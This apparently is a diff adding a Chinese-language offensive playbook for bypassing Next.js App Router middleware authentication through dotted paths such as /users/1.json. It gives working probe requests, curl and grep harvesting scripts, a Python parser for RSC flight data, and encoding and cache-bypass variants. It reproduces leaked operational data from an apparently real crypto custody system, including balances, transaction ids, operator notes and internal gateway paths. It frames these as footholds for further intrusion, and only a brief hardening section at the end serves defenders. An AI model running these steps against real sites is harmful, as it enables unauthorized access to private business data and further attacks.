@@ -1,0 +1,260 @@
+# Next.js App Router 中间件 matcher 「含点路径」鉴权跳过
+
+> 同一条原语的两个实测实例：
+> - A：`/users/1.json` 渲染受保护后台页（chunk/路由树泄露，medium）
+> - B：`/nodes/1.json` 的动态 Layout 在服务端用内部凭据回源取数，未认证泄露真实资金运营数据（high）
+
+## 1. 原理
+
+Next.js 官方/社区模板常用的 middleware 配置：
+
+```ts
+export const config = {
+  // 排除 api / _next 静态资源 / 以及"任何含点的路径"
+  matcher: ['/((?!api|_next/static|_next/image|favicon.ico|.*\\..*).*)'],
+}
+```
+
+`.*\..*` 的本意是放行 `xxx.js`、`xxx.png` 这类静态资源，但它对**路径任意位置**含点都生效：
+
+- `/users/1.json`  → 含点 → middleware 不执行 → **鉴权整段跳过**
+- `/nodes/1.json`  → 同上（App Router 把 `"1.json"` 当成 `[id]` 的取值）
+- `/login.`        → 含点 → 跳过，但页面路由不存在 → 404
+- `/orders/1.json` → 跳过，静态路由 /orders 无动态子段 → 404
+
+同时 App Router 的动态段 `app/users/[uid]/page.tsx` **不校验参数取值**：收到的 `"1.json"` 直接作为 `params.uid` 传给页面，页面/布局在无会话状态下完成 SSR 与 RSC 渲染。
+
+所以真正成立的组合是：**matcher 跳过 + 真实存在的动态路由承接含点值**。
+
+关键区别：这是 "skip"（中间件根本没跑），不是会话伪造。它不给你 API 写能力，但把受保护页面的完整 HTML + 全部后台 page chunk + 路由树送到手里。**若 Layout 是服务端组件并在 render 阶段用内部服务凭据取数，泄露的就不只是骨架，而是数据本身。**
+
+## 2. 前置条件
+
+- 目标为 Next.js App Router（特征：`x-powered-by: Next.js`、RSC flight 载荷里有 `"__PAGE__"` / `"$L..."`、`self.__next_f.push`）
+- 存在鉴权 middleware，且 matcher 排除了含点路径
+- 已探测到至少一条**受保护动态路由**（如 `/users/[uid]`、`/nodes/[id]`、`/orders/[id]`、`/posts/[slug]`、`/dashboard/[tab]`）
+
+## 3. 复现步骤
+
+### 3.1 探测受保护动态路由
+不给 Cookie 请求候选动态路由，看到重定向到登录即命中：
+
+```
+GET /users/1 HTTP/2
+Host: TARGET
+User-Agent: Mozilla/5.0
+
+→ HTTP/2 307
+  location: https://TARGET/api/auth/signin?callbackUrl=%2Fusers%2F1
+```
+
+### 3.2 打点
+
+```
+GET /users/1.json HTTP/2
+Host: TARGET
+User-Agent: Mozilla/5.0
+
+→ HTTP/2 200
+  content-type: text/html; charset=utf-8
+  x-powered-by: Next.js
+  <title>...Admin Panel</title>
+  （响应体 26 万字节级；RSC 树：
+     "children":["users",{"children":[["uid","1.json","d",[]],
+                  {"children":["__PAGE__",...]}]}）
+  引用 DashboardLayout 的页面 chunk：/_next/static/chunks/<layout>.js、
+  以及页面对应的 page chunk）
+```
+
+判定成立的三要素：
+1. 200（不是 307/302）
+2. 响应体里出现 `"uid","1.json"`（或对应动态段名）—— 证明含点值被当作动态段值匹配
+3. 响应体里有后台 Layout/Page chunk 引用 —— 证明是真实页面而非软 404
+
+### 3.3 必做阴性对照（排除"通配放行"误报）
+
+| 请求 | 期望 | 含义 |
+|---|---|---|
+| `GET /users/1` | 307 → /api/auth/signin | 路由确实被保护 |
+| `GET /orders/1.json` | 404（无动态子段） | 200 不是"所有含点路径都放行" |
+| `GET /zzq9/1.json` | 404 | 不存在的顶层段 + 含点仍是 404 |
+| `GET /login.` | 404 | 纯尾点无法凭空承接路由 |
+| `GET /login` | 200 | 公共页正常 |
+
+任一条不符合，说明 200 另有原因（边缘缓存、SPA 兜底、nginx try_files），不要下结论。
+
+### 3.4 变体（换后缀 / 编码）
+
+```
+1.json   1.txt   1.png   1.0   1..   1%2Ejson   1.json/   1;.json
+```
+
+- Next 会把 `%2E` 解码后再路由，`/users/1%2Ejson` 通常同样成立。
+- 尾点 `/users/1.` 往往被框架吃成 404（不是"承接"），别用它当判据。
+- Query 里含点无效：matcher 匹配的是 pathname，`/users/1?x=.json` 仍然走中间件并拦截。
+- **页面路由成立 ≠ API 路由成立**：`/api/xxx.json` 通常仍被中间件前缀规则拦住（实测 307），别把页面结论外推到 API。
+
+### 3.5 收割 chunk 与接口清单
+
+```bash
+curl -sk https://TARGET/users/1.json -o page.html
+grep -oE '/_next/static/chunks/[^"]+\.js' page.html | sort -u > chunks.txt
+while read -r c; do
+  curl -sk "https://TARGET$c" >> all.js
+done < chunks.txt
+grep -oE '"/api/[a-zA-Z0-9_/-]+"' all.js | sort -u
+grep -oE '"/[a-z0-9-]+/api/[a-zA-Z0-9_/-]+"' all.js | sort -u
+```
+
+产出的 admin API 清单 + 页面 chunk 是下一步（伪造会话 / 越权 / 未授权 API）的入口。
+
+## 4. 案例 B：动态 Layout 服务端预取 → 未认证泄露真实业务数据
+
+### 4.1 现象
+
+```
+GET /nodes/1 HTTP/2
+→ HTTP/2 307
+  location: https://TARGET/api/auth/signin?callbackUrl=%2Fnodes%2F1
+
+GET /nodes/1.json HTTP/2
+Host: TARGET
+User-Agent: Mozilla/5.0
+Accept: text/html
+
+→ HTTP/2 200
+  content-type: text/html; charset=utf-8
+  41448 bytes
+```
+
+响应体 `self.__next_f` flight 的第 4 号节点就是 DashboardLayout 序列化的 props：
+
+```json
+{"initialAlerts":{"alerts":[
+  {"severity":"warning","key":"hot-reserve:xrp-mainnet",
+   "message":"... hot reserve 低于下限，无法支付提现",
+   "detail":"bakiye 1.744487 - rezerv ... harcanabilir 0.744477 < asgari net cekim 0.952"},
+  {"key":"venue-float-low:trx","message":"... 0.040978 < 60"},
+  {"key":"venue-float-low:usdt","message":"... 0.0255872 < 50"},
+  {"key":"stuck-accepted-deposit:153",
+   "detail":"13560.9999999999997379 stn, 2025-10-25T10:01:58 ... txid 0xe38240c0..",
+   "ref":{"kind":"deposit","id":153},
+   "actor":"ajan (sahip talimati 2026-10-12)"}
+]}}
+```
+
+`/nodes/0.json`、`/nodes/65535.json` 同样 200；`/zzq9/1.json` → 404（Next 404 页），
+说明 200 来自 `[id]` 动态段承接，不是"含点通配放行"。
+**id 取 0/65535/不存在实体都一样 200 且体积基本一致（41448 vs 41456）→ 数据来自布局级预取，与实体查询无关。**
+
+### 4.2 为什么能拿到数据
+
+两个缺陷叠加：
+
+1. middleware 的 matcher 把含点路径整体放行 → 页面路由没有会话校验；
+2. 该动态路由的 Layout 是 **server component**，在 SSR/RSC 阶段用**内部服务凭据**直连内网 API（网关），取回 `initialAlerts` 等数据后当 props 序列化进 flight 载荷。
+
+即：鉴权只做在 middleware 这一层，页面/布局自身既不校验会话，也不区分"这是不是内部预取"。于是未认证请求直接复用服务端身份拿到了数据。
+
+### 4.3 解析 flight 取数
+
+```bash
+curl -sk https://TARGET/nodes/1.json -o page.html
+
+# 粗取：初始 props 往往一眼可见
+grep -o 'initial[A-Za-z]*.\{0,4000\}' page.html
+
+# 精取：解 self.__next_f.push([1,"..."]) 里的 JSON 转义串
+python3 - <<'EOF'
+import re, json
+s = open('page.html', encoding='utf-8', errors='ignore').read()
+for m in re.finditer(r'self\.__next_f\.push\(\[1,"(.*?)"\]\)', s, re.S):
+    try:
+        seg = json.loads('"' + m.group(1) + '"')
+    except Exception:
+        continue
+    if any(k in seg for k in ('initial', 'alerts', '/api/')):
+        print(seg[:8000])
+EOF
+```
+
+### 4.4 该案例额外暴露面（从 200 页面与 chunk 收割）
+
+- 全部后台导航路由（菜单/权限树）
+- 内部接口：`/api/custody/<path>`、`/api/custody/node-action`（可直接作为未授权 API 探测清单）
+- 部署线索：`/home/app/<app>/gateway.env`（内部网关凭据文件路径，可作为后续路径遍历/读取的靶点提示）
+- 运营处置记录路径（如 `ops/<incident>-<date>/README.md`）与操作人标识
+
+### 4.5 公共页 chunk 直接吐出内网契约（无需任何凭据）
+
+未认证 `GET /login` → 200（14603B，引 13 个 chunk）；把 chunk 全拉下来后，主 chunk（本例 122651B）里的
+i18n/说明文案是**明文**的，直接给出内部服务契约与部署方式：
+
+```
+Every request except GET /health requires the X-API-KEY header...
+Write endpoints additionally record the X-Actor header
+Reachable only inside the ex5_default docker network; the port is not published on the host
+/home/app/custody/gateway.env
+CUSTODY_API_URL   CUSTODY_API_KEY
+/alerts  /sync  /rpc-health  /gateway/status
+```
+
+价值：不用碰内网就得到「网关位置 + 鉴权头名 + 允许匿名的方法（GET /health）+ 写操作审计头 + env 文件路径」，
+为后续 SSRF/路径遍历/内网横向提供精确地图。这类字符串属于 **inferred** 级情报（说明文案），
+必须再用真实请求验证，不能直接当"已确认的内网配置"写结论。
+
+收割方法：
+
+```bash
+curl -sk https://TARGET/login -o login.html
+grep -oE '/_next/static/chunks/[^"]+\.js' login.html | sort -u > lc.txt
+while read -r c; do echo "== $c"; curl -sk "https://TARGET$c" | \
+  grep -oiE '(X-API-KEY|X-Actor|CUSTODY_API_[A-Z]+|/[a-z0-9_./-]*\.env|[a-z0-9_-]+_default docker network|/health|/alerts|/sync|/rpc-health|/gateway/status)'; done < lc.txt
+```
+
+### 4.6 oracle 语义修正（别误读状态码）
+
+| 请求 | 实测 | 正确解读 |
+|---|---|---|
+| `GET /nodes/1` | 307 → signin | 该**前缀**受 middleware 保护 |
+| `GET /nodes/1.json` | 200 | 中间件被跳过 + 动态段承接 |
+| `GET /api/<prefix>/health` | 401 24B `{"error":"Unauthorized"}` | 代理层统一会话门，**不代表 handler 存在** |
+| `GET /api/<prefix>/<随机单段>` | 401 同体同长 | 同上：任何单段都 401，无法用来枚举 |
+| `OPTIONS /api/<prefix>/health` | 204 | 预检放行 |
+| `POST /api/<prefix>/health` | 405 | 方法不允许，说明路径可能真实存在 |
+| `GET /api/users.json`（受保护前缀） | 307 | 点号后缀**不**绕过 API 中间件 |
+
+结论：307 = 「受中间件保护的前缀」，不是「handler 存在」；401 = 「被会话门拦住」，不是「后端无此接口」。
+两侧信息量都不足以下"接口存在/不存在"的判断，需要结合 405/204 等差异再推断。
+
+## 5. 常见失败原因
+
+| 现象 | 原因 |
+|---|---|
+| `/users/1.json` 仍 307 | matcher 是显式白名单，没排除含点路径 |
+| 200 但响应是通用 404 页 / `__NEXT_DATA__` 结构 | Pages Router，不是 App Router；换看 `"notFound":true` |
+| 404 | 该动态路由不存在，换其它动态段；或 middleware 用 rewrite 把含点路径改写到静态资源 |
+| Cloudflare 返回 404 且 `CF-Cache-Status: HIT` | 打到边缘缓存，加 `Cache-Control: no-cache` 或换个后缀（`.txt`/`.0`）绕过缓存 |
+| 返回 400 `Bad Request` | 上游 nginx/WAF 直接拒绝含点路径，或 Next 版本已对动态段做格式校验 |
+| 200 但没有 Layout chunk | 命中的是公共可访问动态路由，不是受保护页面；换路由 |
+| 200 但 flight 里没有业务数据 | Layout 是 client component 或数据由浏览器端再请求；转去 chunk/API 方向 |
+| 只拿到 401 就判定"没洞" | 401 是会话门，不等于后端不存在；回到页面路由方向继续 |
+| 拿 API 的 307 当作"端点存在" | 307 只说明前缀被中间件保护，与 handler 无关 |
+
+## 6. 影响与延伸
+
+- 泄露：受保护页面的完整 HTML 结构、RSC 路由树、全部后台 page chunk（可反推接口、字段、RBAC 菜单）
+- **升级：server component 预取的敏感 props 会原样落在 flight 里**（余额、告警、内部备注、ID、txid、操作人、文件路径），此时等同未认证读取后台数据接口
+- 公共页 chunk 泄露内部网关契约（鉴权头、网络隔离、env 路径）→ 直接变成内网攻击面清单
+- 常配合使用：chunk 里硬编码的 API base / NextAuth 配置 / 前端权限常量 → 未授权 API 探测
+- 仍是读方向：写操作取决于 API 层是否另有鉴权
+
+## 7. 加固建议（给防守方）
+
+```ts
+export const config = {
+  matcher: ['/((?!api|_next/static|_next/image|favicon.ico).*)'],  // 去掉 .*\..*
+}
+```
+
+改为只放过 `_next/static`、`_next/image` 且校验扩展名白名单；动态段页面在 server 侧（而不是 middleware 层）做会话校验；服务端预取的敏感 props 不要下发到公开渲染载荷里；不要把内部网关契约/凭据文件名写进前端 i18n 文案。
